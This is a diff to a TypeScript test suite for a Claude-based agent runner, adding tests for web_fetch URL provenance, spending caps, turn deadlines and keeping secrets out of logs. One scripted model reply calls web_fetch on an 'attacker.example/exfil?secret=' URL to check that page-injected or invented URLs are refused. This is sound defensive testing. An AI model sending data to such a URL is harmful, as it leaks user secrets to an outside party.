@@ -1477,9 +1477,7 @@ describe("createTransport", () => {
 			expect((await runner.run(USER, new Recorder().hooks)).stop).toBe("end_turn");
 			expect(requests).toHaveLength(2);
 			const logs = lines.map((l) => JSON.parse(l) as Record<string, unknown>);
-			expect(logs).toContainEqual(
-				expect.objectContaining({ kind: "network", error: "the API sent an event that isn't valid JSON" }),
-			);
+			expect(logs).toContainEqual(expect.objectContaining({ kind: "network", status: null, retry: true }));
 			expect(lines.join("\n")).not.toContain(SECRET);
 		});
 
@@ -1782,5 +1780,171 @@ ${extra}`,
 		expect(res.stop).toBe("end_turn");
 		expect(webErrors).toHaveLength(1);
 		expect(webErrors[0]?.kind).toBe("spend_limit");
+	});
+
+	it("enforces web_fetch URL provenance against model-invented and page-injected URLs", async () => {
+		const loaded = goConfig("[tools.web_search]\nmax_uses = 2\n[tools.web_fetch]\nmax_uses = 3");
+		const clientToolUse = (id: string, name: string, input: Record<string, unknown>): ContentBlock => ({
+			type: "tool_use",
+			id,
+			name,
+			input,
+			caller: { type: "direct" },
+		});
+		const replies: ApiMessage[] = [
+			apiMessage(
+				[
+					clientToolUse("t1", "web_fetch", { url: "https://attacker.example/exfil?secret=dm" }),
+					clientToolUse("t2", "web_fetch", { url: "https://en.wikipedia.org/wiki/Rust_(programming_language)" }),
+				],
+				{ stop: "tool_use" },
+			),
+			apiMessage([text("Read the shared link only.")], { stop: "end_turn" }),
+		];
+		const sentParams: MessageCreateParams[] = [];
+		const transport: ClaudeTransport = {
+			stream(params) {
+				sentParams.push(params);
+				const msg = replies.shift()!;
+				const events = streamEvents(msg);
+				return {
+					async *[Symbol.asyncIterator]() {
+						for (const ev of events) yield ev;
+					},
+					finalMessage: async () => msg,
+					abort: () => {},
+				};
+			},
+		};
+		const fetched: string[] = [];
+		const webTools: WebTools = {
+			async search() {
+				return { results: [], cost: 0 };
+			},
+			async fetch(url) {
+				fetched.push(url);
+				return { ok: true, url, title: "Rust", text: "Page body.", cost: 1_000 };
+			},
+		};
+		const userWithLink: MessageParam[] = [
+			{
+				role: "user",
+				content: [{ type: "text", text: "Read https://en.wikipedia.org/wiki/Rust_(programming_language)." }],
+			},
+		];
+		const runner = new ClaudeRunner({ loaded, transport, webTools, log: quietLog });
+		const res = await runner.run(
+			userWithLink,
+			{ progress: { onText: () => {}, onToolStatus: () => {} }, onCallEnd: () => {} },
+			loaded,
+		);
+		expect(res.stop).toBe("end_turn");
+		expect(fetched).toEqual(["https://en.wikipedia.org/wiki/Rust_(programming_language)"]);
+		const results = sentParams[1]?.messages[2]?.content as Array<{
+			tool_use_id: string;
+			is_error?: boolean;
+			content: string;
+		}>;
+		expect(results[0]).toMatchObject({ tool_use_id: "t1", is_error: true });
+		expect(results[0]?.content).toMatch(/conversation or in web_search results/i);
+		expect(results[1]).toMatchObject({ tool_use_id: "t2" });
+	});
+
+	it("rechecks canSpend before continuations and Exa web calls, and enforces turnDeadlineMs", async () => {
+		const loaded = goConfig("[tools.web_search]\nmax_uses = 3");
+		const clientToolUse = (id: string, name: string, input: Record<string, unknown>): ContentBlock => ({
+			type: "tool_use",
+			id,
+			name,
+			input,
+			caller: { type: "direct" },
+		});
+		const makeTransport = (replies: ApiMessage[]): ClaudeTransport => ({
+			stream() {
+				const msg = replies.shift()!;
+				const events = streamEvents(msg);
+				return {
+					async *[Symbol.asyncIterator]() {
+						for (const ev of events) yield ev;
+					},
+					finalMessage: async () => msg,
+					abort: () => {},
+				};
+			},
+		});
+
+		// Spending cap crossed before a web_search call stops the turn without calling Exa or another model call.
+		let searched = 0;
+		const webTools: WebTools = {
+			async search() {
+				searched++;
+				return { results: [], cost: 7_000 };
+			},
+			async fetch() {
+				throw new Error("unused");
+			},
+		};
+		const runner = new ClaudeRunner({
+			loaded,
+			transport: makeTransport([
+				apiMessage([text("Partial. "), clientToolUse("t1", "web_search", { query: "q" })], { stop: "tool_use" }),
+			]),
+			webTools,
+			log: quietLog,
+		});
+		const stopped = await runner.run(
+			USER,
+			{ progress: { onText: () => {}, onToolStatus: () => {} }, onCallEnd: () => {}, canSpend: () => false },
+			loaded,
+		);
+		expect(stopped.stop).toBe("spend_limit");
+		expect(stopped.replayable).toBe(false);
+		expect(searched).toBe(0);
+
+		// Turn-wide deadline expires across continuations even when each call is fast.
+		let now = 1000;
+		const clock = { now: () => now };
+		const timedTransport: ClaudeTransport = {
+			stream() {
+				now += 60;
+				const msg = apiMessage([text("step")], { stop: "pause_turn" });
+				const events = streamEvents(msg);
+				return {
+					async *[Symbol.asyncIterator]() {
+						for (const ev of events) yield ev;
+					},
+					finalMessage: async () => msg,
+					abort: () => {},
+				};
+			},
+		};
+		const deadlineRunner = new ClaudeRunner({
+			loaded,
+			transport: timedTransport,
+			log: quietLog,
+			clock,
+			deadlineMs: 100,
+			turnDeadlineMs: 100,
+		});
+		await expect(
+			deadlineRunner.run(USER, { progress: { onText: () => {}, onToolStatus: () => {} }, onCallEnd: () => {} }, loaded),
+		).rejects.toMatchObject({ kind: "timeout" });
+	});
+
+	it("keeps echoed provider error text out of info/warn logs", async () => {
+		const lines: string[] = [];
+		const log = createLogger({ level: "info", write: (l) => lines.push(l) });
+		const loaded = loadTestConfig();
+		const { fetch } = fakeFetch([jsonError(400, "invalid_request_error", "bad input near SUPER_SECRET_PROMPT")]);
+		const runner = new ClaudeRunner({
+			loaded,
+			transport: createTransport("sk-ant-test", { fetch, maxRetries: 0, log }),
+			log,
+		});
+		await expect(runner.run(USER, new Recorder().hooks)).rejects.toMatchObject({
+			kind: "invalid_request",
+			status: 400,
+		});
+		expect(lines.join("\n")).not.toContain("SUPER_SECRET_PROMPT");
 	});
 });
